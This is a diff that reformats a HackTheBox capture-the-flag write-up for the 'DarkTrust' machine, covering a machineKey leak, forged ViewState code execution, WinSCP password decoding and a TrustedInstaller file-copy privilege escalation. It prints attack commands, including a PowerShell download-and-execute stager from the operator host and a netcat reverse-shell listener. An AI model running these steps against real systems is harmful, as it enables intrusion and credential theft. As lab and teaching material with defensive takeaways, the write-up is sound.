@@ -1,4 +1,4 @@
-# HackTheBox DarkTrust By Syntropy Security
+# DarkTrust
 
 ## Executive Summary
 
@@ -46,12 +46,12 @@ A full TCP sweep came back almost entirely filtered, which immediately framed th
 nmap --privileged -Pn -p- -T4 -oA recon/nmap_all $IP
 ```
 
-<pre>
+```
 Not shown: 65533 filtered tcp ports (no-response)
 PORT     STATE SERVICE
 443/tcp  open  https
 3389/tcp open  ms-wbt-server
-</pre>
+```
 
 I ran a service and certificate scan against the two open ports.
 
@@ -59,7 +59,7 @@ I ran a service and certificate scan against the two open ports.
 nmap -Pn -sV -sC -p 443,3389 -oN recon/nmap_services.nmap $IP
 ```
 
-<pre>
+```
 443/tcp  open  ssl/https?
 | ssl-cert: Subject: commonName=DarkTrust
 | Subject Alternative Name: DNS:DarkTrust
@@ -69,7 +69,7 @@ nmap -Pn -sV -sC -p 443,3389 -oN recon/nmap_services.nmap $IP
 |_SHA-256: 8b3d 25a0 f004 e6f3 b8c0 4d85 cdc5 755c 2a46 4327 179f ec90 4070 43ab f2c5 de8e
 3389/tcp open  ms-wbt-server Microsoft Terminal Services
 Service Info: OS: Windows; CPE: cpe:/o:microsoft:windows
-</pre>
+```
 
 The certificate names the host `DarkTrust` and is self-signed, so there was no internal PKI to read. Two facts shaped everything that followed. First, the site is ASP.NET and its server header is `Microsoft-IIS/10.0`, which means the requests to pay attention to are the ones the application framework authenticates rather than the ones it merely parses. Second, only IIS and RDP are reachable, so the interactive logon on `3389/tcp` is going to matter as soon as I have a credential for it.
 
@@ -80,11 +80,11 @@ export IP=10.129.85.168
 export LHOST=10.10.17.155   # tun0
 ```
 
-The landing page is a small marketing site, titled *DarkTrust Advisory*, served as a static `index.html` alongside the ASP.NET application.
+The landing page is a small marketing site, titled _DarkTrust Advisory_, served as a static `index.html` alongside the ASP.NET application.
 
-![Full-port nmap output showing only 443 and 3389 open, plus the DarkTrust service scan](images/01_recon.png)
+![Full-port nmap output showing only 443 and 3389 open, plus the DarkTrust service scan](../.gitbook/assets/01_recon.png)
 
-*Kali: only IIS over TLS and RDP are reachable, and the certificate names the host DarkTrust.*
+_Kali: only IIS over TLS and RDP are reachable, and the certificate names the host DarkTrust._
 
 ## 2. Leaking the ASP.NET `machineKey` (iis2bleed, `CVE-2026-145705`)
 
@@ -96,15 +96,15 @@ I started with the fingerprint stage, which only decides whether the target is w
 python3 iis2bleed_leak.py --detect https://$IP
 ```
 
-<pre>
+```
 [*] Fingerprinting https://10.129.85.168/ ...
-[+] HTTP 200 | Server: Microsoft-IIS/10.0 | X-Powered-By: ASP.NET | Accept-Ranges: &lt;none&gt;
+[+] HTTP 200 | Server: Microsoft-IIS/10.0 | X-Powered-By: ASP.NET | Accept-Ranges: <none>
 [+] Negotiated protocol: h2
 [*] Discovering a static, range-capable target ...
 [+] Range-capable static target FOUND: https://10.129.85.168/index.html (Accept-Ranges: bytes, Content-Range: bytes 0-15/10456)
 [!] /index.html: 17 parts for a 17-range request -> LIKELY VULNERABLE
 [+] Verdict: LIKELY VULNERABLE
-</pre>
+```
 
 The site advertises HTTP/2 (`h2`) over ALPN, `X-Powered-By: ASP.NET`, and a static `index.html` that honours byte ranges. A first pass with the generic leak mode pulled 800 bytes of out-of-bounds heap back but found no structured secrets in it, which is a common outcome because the relevant configuration page has to be resident in the process at the moment of the request.
 
@@ -115,7 +115,7 @@ python3 iis2bleed_leak.py --path /index.html check https://$IP   # -> loot/phase
 python3 iis2bleed_leak.py --path /index.html leak  https://$IP   # -> loot/phase1_gody_leak.txt
 ```
 
-<pre>
+```
 [+] Vehicle: /index.html (10456 bytes, SHA256 c93d12cbbed0a128…)
 [*] Cache placement request /WEB~1.CON: [404, 404]
 [*] Offset 10200: HTTP/2 stream reset: 8
@@ -124,20 +124,20 @@ python3 iis2bleed_leak.py --path /index.html leak  https://$IP   # -> loot/phase
 [+] Exact stale range at offset 8408; 8408 out-of-bounds bytes
 [+] Explicit machineKey recovered from the out-of-bounds tail
 [*] Validation algorithm: SHA1
-</pre>
+```
 
 The recovered keys (`loot/machinekey.txt`) carry the legacy algorithms that make forgery practical: `validation=SHA1` and `decryption=3DES`. The key values are the crown jewels of the box and are redacted here; the working copies stayed in `loot/`.
 
-<pre>
-validationkey=&lt;redacted&gt;
-decryptionkey=&lt;redacted&gt;
+```
+validationkey=<redacted>
+decryptionkey=<redacted>
 validation=SHA1
 decryption=3DES
-</pre>
+```
 
-![iis2bleed check and leak output recovering the ASP.NET machineKey with the validation and decryption key values redacted](images/02_machinekey_leak.png)
+![iis2bleed check and leak output recovering the ASP.NET machineKey with the validation and decryption key values redacted](../.gitbook/assets/02_machinekey_leak.png)
 
-*Kali: the HTTP/2 multi-range over-read returns the process-resident machineKey; the key values are redacted here.*
+_Kali: the HTTP/2 multi-range over-read returns the process-resident machineKey; the key values are redacted here._
 
 > **Warning:** An earlier attempt with an unrelated "IIS2Bleed" toolkit returned a plausible-looking but bogus key and a false "vulnerable" verdict. The confirmable leak only came from the PoC whose `check` stage first proves the stale range at a concrete offset, so I treat any key as unverified until a forged token is accepted by the server. That server-side acceptance check is the real proof, not the tool's own optimism.
 
@@ -153,13 +153,13 @@ python3 viewstate_gen.py --template loot/legacy_template.bin \
   --cmd "whoami" --post https://$IP/Default.aspx
 ```
 
-<pre>
+```
 [+] command length=6 payload=4101 bytes signed=5496 chars alg=SHA1
 [+] self-check MAC match: True
 [+] POST https://10.129.85.168/Default.aspx -> HTTP 500 (3490 bytes, Microsoft-IIS/10.0)
-</pre>
+```
 
-A `500` here is the expected success signal, not a failure. The gadget runs `cmd.exe /c <command>` during deserialization, and the page render then throws because the ViewState stream is not a real gridded page state; the server returns the generic *Runtime Error* page with the deserialization detail suppressed because `customErrors` is on.
+A `500` here is the expected success signal, not a failure. The gadget runs `cmd.exe /c <command>` during deserialization, and the page render then throws because the ViewState stream is not a real gridded page state; the server returns the generic _Runtime Error_ page with the deserialization detail suppressed because `customErrors` is on.
 
 To confirm execution from outside the process, I pointed the payload at reachable URLs on my own HTTP server and watched the access log. The requests arrived from the target, which proves server-side execution independently of anything the page rendered.
 
@@ -167,10 +167,10 @@ To confirm execution from outside the process, I pointed the payload at reachabl
 python3 -m http.server 8000
 ```
 
-<pre>
+```
 10.129.85.168 - - "GET /curl_probe HTTP/1.1" 404 -
 10.129.85.168 - - "GET /native_probe HTTP/1.1" 404 -
-</pre>
+```
 
 The `404` is only because those probe filenames do not exist; the durable evidence is that the target made the requests at all. With execution confirmed, I served a small PowerShell stager over the same HTTP server and pointed the ViewState at it.
 
@@ -178,7 +178,7 @@ The `404` is only because those probe filenames do not exist; the durable eviden
 iwr http://10.10.17.155:8000/stager.ps1 | iex
 ```
 
-<pre>
+```
 # nc -lvnp 4444
 listening on [any] 4444 ...
 10.129.85.168: inverse host lookup failed: Unknown host
@@ -189,14 +189,14 @@ darktrust\svc_web
 PS C:\Windows\System32\inetsrv> hostname; whoami; type C:\Users\svc_web\Desktop\user.txt
 DarkTrust
 darktrust\svc_web
-&lt;USER_FLAG_REDACTED&gt;
-</pre>
+<USER_FLAG_REDACTED>
+```
 
 The shell runs as the application-pool identity `DARKTRUST\svc_web` from `C:\Windows\System32\inetsrv`. That identity is enough to read the user flag at `C:\Users\svc_web\Desktop\user.txt`.
 
-![viewstate_gen signing and posting the forged ViewState, target-side probe callbacks, and the resulting svc_web shell reading user.txt with the flag redacted](images/03_viewstate_rce.png)
+![viewstate\_gen signing and posting the forged ViewState, target-side probe callbacks, and the resulting svc\_web shell reading user.txt with the flag redacted](../.gitbook/assets/03_viewstate_rce.png)
 
-*Kali: the forged ViewState is accepted (HTTP 500), the probes callback, and the stager lands as svc_web; the user flag is redacted.*
+_Kali: the forged ViewState is accepted (HTTP 500), the probes callback, and the stager lands as svc\_web; the user flag is redacted._
 
 **user.txt** (`C:\Users\svc_web\Desktop\user.txt`): `<USER_FLAG_REDACTED>`
 
@@ -208,15 +208,15 @@ As `svc_web` I enumerated the installed applications. A WinSCP installation left
 type "C:\Program Files\WinSCP\WinSCP.ini"
 ```
 
-<pre>
+```
 [Configuration]
 JumpList=sarah@dc.darktrust.htb
 
 [Sessions\sarah@dc.darktrust.htb]
 HostName=dc.darktrust.htb
 UserName=sarah
-Password=&lt;redacted&gt;
-</pre>
+Password=<redacted>
+```
 
 WinSCP's non-master-password storage is not a hash; it is a byte transform keyed by `UserName` and `HostName`. Each stored byte is hex-encoded and recovered with `plain = (~(cipher ^ 0xA3)) & 0xFF`, after which the version header, padding, and the `UserName+HostName` prefix are stripped. Because the session is keyed by its own host and user fields, the decoder needs both, which is why pulling the whole `[Sessions\sarah@...]` block matters rather than just the `Password` line.
 
@@ -227,24 +227,24 @@ python3 winscp_decrypt.py --ini WinSCP.ini \
   --section 'Sessions\sarah@dc.darktrust.htb'
 ```
 
-<pre>
+```
 sarah
-&lt;SARAH_PASSWORD_REDACTED&gt;
-</pre>
+<SARAH_PASSWORD_REDACTED>
+```
 
 The recovered password is stored in `loot/sarah_password.txt` and is redacted here. It is a working logon for the interactive session on `3389/tcp`.
 
-![WinSCP.ini saved session for sarah and the winscp_decrypt.py output with the password redacted](images/04_winscp_ini.png)
+![WinSCP.ini saved session for sarah and the winscp\_decrypt.py output with the password redacted](../.gitbook/assets/04_winscp_ini.png)
 
-*Kali: WinSCP stores sarah's session password with a reversible transform, so the saved session decodes back to plaintext.*
+_Kali: WinSCP stores sarah's session password with a reversible transform, so the saved session decodes back to plaintext._
 
 ## 5. RDP and the interactive token
 
 RDP was the next step, and it needed a small detour. FreeRDP defaults to negotiating NLA (CredSSP) and consults the local Kerberos configuration while doing so. My Kali `/etc/krb5.conf` still pointed at an unrelated lab realm, so the connection failed with KDC errors that had nothing to do with the target.
 
-<pre>
+```
 [ERROR][com.winpr.sspi.Kerberos] - [krb5glue_get_init_creds]: krb5_init_creds_get (Cannot contact any KDC for realm 'MILLENNIUM.CORP' [-1765328228])
-</pre>
+```
 
 I fixed it by giving FreeRDP a Kerberos configuration with no default realm and forcing TLS-only security instead of NLA, which sidesteps the Kerberos exchange entirely.
 
@@ -257,32 +257,32 @@ KRB5_CONFIG=/tmp/krb5-empty.conf xfreerdp3 /v:$IP /u:sarah /p:'<SARAH_PASSWORD_R
 
 Rather than drive a graphical desktop, I used RDP's alternate-shell option to launch a small stager (`share/http/rdp_shell.cmd`) as the session's shell. It pulls a PowerShell stager that connects back to a listener on the operator host.
 
-<pre>
+```
 [20:35:06] connection from ('10.129.85.168', 50839)
 [stager] connected as DARKTRUST\sarah on DARKTRUST
-</pre>
+```
 
 The value of this session is not the command shell; it is the logon type. An RDP logon is an interactive logon, and the Windows servicing component abused in the next section gates its privileged operation on exactly that. The tool's own preflight confirms the caller holds an interactive token, so the RDP hop is a prerequisite rather than a convenience.
 
-![FreeRDP command with the Kerberos KDC errors for MILLENNIUM.CORP and the alternate-shell stager landing as DARKTRUST sarah](images/05_rdp_sarah.png)
+![FreeRDP command with the Kerberos KDC errors for MILLENNIUM.CORP and the alternate-shell stager landing as DARKTRUST sarah](../.gitbook/assets/05_rdp_sarah.png)
 
-*Kali: forcing TLS-only security past the stale Kerberos realm, then the alternate-shell stager returning an interactive sarah session.*
+_Kali: forcing TLS-only security past the stale Kerberos realm, then the alternate-shell stager returning an interactive sarah session._
 
 The alternate shell confirms the session from the operator side, but it is worth seeing the desktop itself. Inside the session, the server configuration tool names the machine `DARKTRUST` in the `WORKGROUP` workgroup and shows the remote desktop service enabled, which matches the standalone host the certificate scan suggested.
 
-![Server configuration tool showing the DARKTRUST computer name, the WORKGROUP workgroup, and Remote desktop enabled](images/10_rdp_workgroup.png)
+![Server configuration tool showing the DARKTRUST computer name, the WORKGROUP workgroup, and Remote desktop enabled](../.gitbook/assets/10_rdp_workgroup.png)
 
-*RDP session: the host is standalone in a `WORKGROUP`, with the remote desktop service enabled.*
+_RDP session: the host is standalone in a `WORKGROUP`, with the remote desktop service enabled._
 
 Behind that session the alternate shell lands on a normal command prompt as `sarah`, which is the interactive logon the servicing primitive in the next section requires.
 
-![Command prompt inside the RDP session showing the PS C:\Users\sarah> prompt](images/09_rdp_sarah_prompt.png)
+![Command prompt inside the RDP session showing the PS C:\Users\sarah> prompt](../.gitbook/assets/09_rdp_sarah_prompt.png)
 
-*RDP session: the alternate shell drops to a `C:\Users\sarah` command prompt inside the interactive desktop.*
+_RDP session: the alternate shell drops to a `C:\Users\sarah` command prompt inside the interactive desktop._
 
 ## 6. TrustFall: the CBS external transformer executor (`CVE-2026-88235`)
 
-Windows Component-Based Servicing (CBS) runs its work through `TiWorker.exe`, which runs as `TrustedInstaller` and, by design, owns enough privilege to replace operating-system files. `CVE-2026-88235` is the observation that the CBS `ICbsSession9` interface exposes an *external transformer executor* to a caller that merely holds an interactive token. The caller does not need administrative rights. The executor then performs file operations with `TiWorker.exe`'s identity, so an unprivileged interactive user can ask `TrustedInstaller` to read, move, or copy files the user cannot touch. The DAEDALUS-CBS proof of concept (`cbs_runner.exe`) drives that interface.
+Windows Component-Based Servicing (CBS) runs its work through `TiWorker.exe`, which runs as `TrustedInstaller` and, by design, owns enough privilege to replace operating-system files. `CVE-2026-88235` is the observation that the CBS `ICbsSession9` interface exposes an _external transformer executor_ to a caller that merely holds an interactive token. The caller does not need administrative rights. The executor then performs file operations with `TiWorker.exe`'s identity, so an unprivileged interactive user can ask `TrustedInstaller` to read, move, or copy files the user cannot touch. The DAEDALUS-CBS proof of concept (`cbs_runner.exe`) drives that interface.
 
 The first command is a non-destructive capability check. `check` only confirms that the caller holds an interactive token and that `ICbsSession9` activation and the executor creation succeed.
 
@@ -290,20 +290,20 @@ The first command is a non-destructive capability check. `check` only confirms t
 .\cbs_runner.exe check
 ```
 
-<pre>
+```
 CVE-2026-88235 | TRUSTEDINSTALLER PRIMITIVE
   INTERACTIVE token:                         yes
   CoCreateInstance(ICbsSession9)               0x00000000
   ICbsSession9::Initialize                     0x00000000
   CreateExternalTransformerExecutor            0x00000000
   [VULNERABLE] Low-privilege INTERACTIVE caller obtained the privileged executor.
-</pre>
+```
 
 All four HRESULTs are `S_OK` (`0x00000000`), and the tool reports the primitive available. The next stage is to translate a file primitive into code execution by placing a payload where a privileged process will load it.
 
-![cbs_runner.exe check reporting an interactive token, successful ICbsSession9 activation, and the privileged executor as vulnerable](images/06_trustfall_check.png)
+![cbs\_runner.exe check reporting an interactive token, successful ICbsSession9 activation, and the privileged executor as vulnerable](../.gitbook/assets/06_trustfall_check.png)
 
-*RDP session: the CBS executor preflight confirms an interactive caller reaches the TrustedInstaller-context executor.*
+_RDP session: the CBS executor preflight confirms an interactive caller reaches the TrustedInstaller-context executor._
 
 ## 7. The `tzres.dll` trigger that never fired
 
@@ -315,10 +315,10 @@ The first attempt copied the payload into the `wbem` directory, which is the his
 .\cbs_runner.exe copy --src C:\Users\Public\tzres_v2.dll --dst C:\Windows\System32\wbem\tzres.dll
 ```
 
-<pre>
+```
 [*] COPY DATA SUCCESS
 target-exists: yes
-</pre>
+```
 
 The copy itself is significant: an unprivileged interactive user just wrote a binary into a protected system directory as `TrustedInstaller`, and the tool verified the target hash. But the trigger did not fire. Starting `systeminfo` did not load the staged DLL; a freshly created `WmiPrvSE.exe` never mapped `tzres.dll`, no marker file appeared, and no callback landed. This build does not resolve the WMI time-zone resource from the `wbem` directory.
 
@@ -330,11 +330,11 @@ I tried the sibling location, replacing the real resource DLL in `System32`. The
 Get-FileHash C:\Windows\System32\tzres.dll -Algorithm SHA256
 ```
 
-<pre>
+```
 [*] MOVE DATA SUCCESS
 [*] COPY DATA SUCCESS
 Hash : 139FF9805569A6AB33CB558C31A26E05720DAC6B9BBEE0E1D498A9097DED92C5
-</pre>
+```
 
 Running `systeminfo` from both the `sarah` and `svc_web` shells, including after killing the cached `WmiPrvSE` processes, still produced no `NETWORK SERVICE` callback and no marker entry. To separate "the trigger is dead" from "the payload is broken", I loaded the DLL directly through `LoadLibrary` from the `sarah` shell; the callback executed there and then, which proves the DLL is good and it is the load path that never happens. `SigmaPotato` was staged as the fallback `SeImpersonatePrivilege` step but was never reached, because the primitive that did work made it unnecessary.
 
@@ -351,7 +351,7 @@ cmd /c "mklink /J C:\Users\Public\admd C:\Users\Administrator\Desktop"
 .\cbs_runner.exe copy --src C:\Users\Public\admd --dst C:\Users\Public\AdmDesktop --type Directory
 ```
 
-<pre>
+```
   type:        Directory
   CoInitializeEx                               0x00000000
   CoCreateInstance(ICbsSession9)               0x00000000
@@ -360,7 +360,7 @@ cmd /c "mklink /J C:\Users\Public\admd C:\Users\Administrator\Desktop"
   Executor::Commit                             0x00000000
 [*] COPY DATA SUCCESS
 target-exists: yes
-</pre>
+```
 
 The privileged copy staged the Administrator desktop in a readable location.
 
@@ -369,46 +369,46 @@ Get-ChildItem C:\Users\Public\AdmDesktop -Recurse
 Get-Content C:\Users\Public\AdmDesktop\root.txt
 ```
 
-<pre>
+```
 C:\Users\Public\AdmDesktop\desktop.ini    282
 C:\Users\Public\AdmDesktop\root.txt        34
-&lt;ROOT_FLAG_REDACTED&gt;
-</pre>
+<ROOT_FLAG_REDACTED>
+```
 
 The negative space is the lesson: the head of this chain will always be the file primitive, and any place the primitive writes should be considered reachable regardless of which specific load trigger the operator came looking for.
 
-![Directory junction to the Administrator desktop, the TrustFall directory copy succeeding with all stages returning success, and root.txt read with the flag redacted](images/07_junction_root.png)
+![Directory junction to the Administrator desktop, the TrustFall directory copy succeeding with all stages returning success, and root.txt read with the flag redacted](../.gitbook/assets/07_junction_root.png)
 
-*RDP session: the junction makes the caller-side stat pass, and the TrustedInstaller-context copy returns root.txt; the flag is redacted.*
+_RDP session: the junction makes the caller-side stat pass, and the TrustedInstaller-context copy returns root.txt; the flag is redacted._
 
 **root.txt** (`C:\Users\Administrator\Desktop\root.txt`, read as `TrustedInstaller`): `<ROOT_FLAG_REDACTED>`
 
 ## 9. Tooling and evidence
 
-| Artifact | Purpose |
-| :--- | :--- |
-| `iis2bleed_leak.py` | HTTP.sys multi-range heap over-read (`CVE-2026-145705`); evidence in `loot/phase1_gody_*.txt`, `loot/machinekey.txt` |
-| `viewstate_gen.py` + `loot/legacy_template.bin` | Legacy `ObjectStateFormatter` forger (`HMAC-SHA1` + `TypeConfuseDelegate`) |
-| `winscp_decrypt.py` | WinSCP reversible saved-password decoder (`loot/sarah_password.txt`) |
-| `share/http/stager.ps1`, `sarah_stager.ps1`, `rdp_shell.cmd` | Alternate-shell and ViewState stagers (ports 4445/4446) |
-| `share/http/cbs_runner.exe` | DAEDALUS-CBS proof of concept (`CVE-2026-88235`) |
-| `share/http/tzres_v2.dll` | x64 callback payload, SHA-256 `139FF980…D92C5` (staged, load trigger dead) |
-| `share/http/sigma_potato.exe` | SigmaPotato fallback, staged but not reached |
-| `loot/phase5_trustfall.txt` | TrustFall stage evidence and the junction deviation note |
+| Artifact                                                     | Purpose                                                                                                              |
+| ------------------------------------------------------------ | -------------------------------------------------------------------------------------------------------------------- |
+| `iis2bleed_leak.py`                                          | HTTP.sys multi-range heap over-read (`CVE-2026-145705`); evidence in `loot/phase1_gody_*.txt`, `loot/machinekey.txt` |
+| `viewstate_gen.py` + `loot/legacy_template.bin`              | Legacy `ObjectStateFormatter` forger (`HMAC-SHA1` + `TypeConfuseDelegate`)                                           |
+| `winscp_decrypt.py`                                          | WinSCP reversible saved-password decoder (`loot/sarah_password.txt`)                                                 |
+| `share/http/stager.ps1`, `sarah_stager.ps1`, `rdp_shell.cmd` | Alternate-shell and ViewState stagers (ports 4445/4446)                                                              |
+| `share/http/cbs_runner.exe`                                  | DAEDALUS-CBS proof of concept (`CVE-2026-88235`)                                                                     |
+| `share/http/tzres_v2.dll`                                    | x64 callback payload, SHA-256 `139FF980…D92C5` (staged, load trigger dead)                                           |
+| `share/http/sigma_potato.exe`                                | SigmaPotato fallback, staged but not reached                                                                         |
+| `loot/phase5_trustfall.txt`                                  | TrustFall stage evidence and the junction deviation note                                                             |
 
 ## 10. Defensive Takeaways
 
-| Weakness | Mitigation |
-|---|---|
-| HTTP.sys multi-range response handling over-reads one byte past the last requested range (`CVE-2026-145705`), leaking process-resident configuration | Apply the HTTP.sys fix, restrict or normalise multi-range requests at the WAF, and treat any response that returns more parts than requested as a compromise indicator |
-| The ASP.NET application uses a legacy `machineKey` with `SHA1` validation and `3DES` decryption, and the key is reachable in process memory | Set an explicit modern `machineKey` (AES/SHA256), rotate it on any suspected exposure, and keep long-lived secrets out of request-serving process memory where the framework allows it |
-| Forged `__VIEWSTATE` is deserialized after MAC validation, so leaked key material becomes code execution | Enforce ViewState MAC, disable ViewState where it is unused, block unsafe `BinaryFormatter` deserialization at the application or runtime level, and alert on `500`s from `Default.aspx` with oversized `__VIEWSTATE` payloads |
-| The web application runs as an application-pool identity with write access to `C:\Program Files\WinSCP`, exposing a reversibly-encoded saved password | Run the application pool as a least-privilege identity, remove write access to application directories, and never store session passwords with reversible obfuscation; use a master password or key-based authentication |
-| RDP is exposed with no network restriction, and a single recovered credential yields an interactive logon that unlocks the CBS primitive | Require NLA, enforce MFA, restrict `3389/tcp` to management networks, and monitor for interactive logons from unexpected hosts and accounts |
-| The CBS `ICbsSession9` external transformer executor grants any caller holding an interactive token a `TrustedInstaller`-context file primitive (`CVE-2026-88235`) | Apply the servicing fix, monitor `TiWorker.exe` file operations issued outside a servicing window, and treat non-administrative interactive callers invoking the executor as a high-severity alert |
-| The copy primitive writes attacker files into protected directories such as `System32` and `System32\wbem` under a trusted identity | Audit writes into protected system paths by signing and integrity-aware identities, enable file-integrity monitoring on `System32`, and alert on new binaries whose signer is not Microsoft |
-| A directory junction lets a low-privileged user redirect a privileged file operation past a caller-side check | Monitor reparse-point creation in user-writable directories, and treat privileged services that follow user-created junctions as a design hazard |
+| Weakness                                                                                                                                                           | Mitigation                                                                                                                                                                                                                     |
+| ------------------------------------------------------------------------------------------------------------------------------------------------------------------ | ------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------------ |
+| HTTP.sys multi-range response handling over-reads one byte past the last requested range (`CVE-2026-145705`), leaking process-resident configuration               | Apply the HTTP.sys fix, restrict or normalise multi-range requests at the WAF, and treat any response that returns more parts than requested as a compromise indicator                                                         |
+| The ASP.NET application uses a legacy `machineKey` with `SHA1` validation and `3DES` decryption, and the key is reachable in process memory                        | Set an explicit modern `machineKey` (AES/SHA256), rotate it on any suspected exposure, and keep long-lived secrets out of request-serving process memory where the framework allows it                                         |
+| Forged `__VIEWSTATE` is deserialized after MAC validation, so leaked key material becomes code execution                                                           | Enforce ViewState MAC, disable ViewState where it is unused, block unsafe `BinaryFormatter` deserialization at the application or runtime level, and alert on `500`s from `Default.aspx` with oversized `__VIEWSTATE` payloads |
+| The web application runs as an application-pool identity with write access to `C:\Program Files\WinSCP`, exposing a reversibly-encoded saved password              | Run the application pool as a least-privilege identity, remove write access to application directories, and never store session passwords with reversible obfuscation; use a master password or key-based authentication       |
+| RDP is exposed with no network restriction, and a single recovered credential yields an interactive logon that unlocks the CBS primitive                           | Require NLA, enforce MFA, restrict `3389/tcp` to management networks, and monitor for interactive logons from unexpected hosts and accounts                                                                                    |
+| The CBS `ICbsSession9` external transformer executor grants any caller holding an interactive token a `TrustedInstaller`-context file primitive (`CVE-2026-88235`) | Apply the servicing fix, monitor `TiWorker.exe` file operations issued outside a servicing window, and treat non-administrative interactive callers invoking the executor as a high-severity alert                             |
+| The copy primitive writes attacker files into protected directories such as `System32` and `System32\wbem` under a trusted identity                                | Audit writes into protected system paths by signing and integrity-aware identities, enable file-integrity monitoring on `System32`, and alert on new binaries whose signer is not Microsoft                                    |
+| A directory junction lets a low-privileged user redirect a privileged file operation past a caller-side check                                                      | Monitor reparse-point creation in user-writable directories, and treat privileged services that follow user-created junctions as a design hazard                                                                               |
 
----
+***
 
-*Syntropy Security Field Manual*
+_Syntropy Security Field Manual_
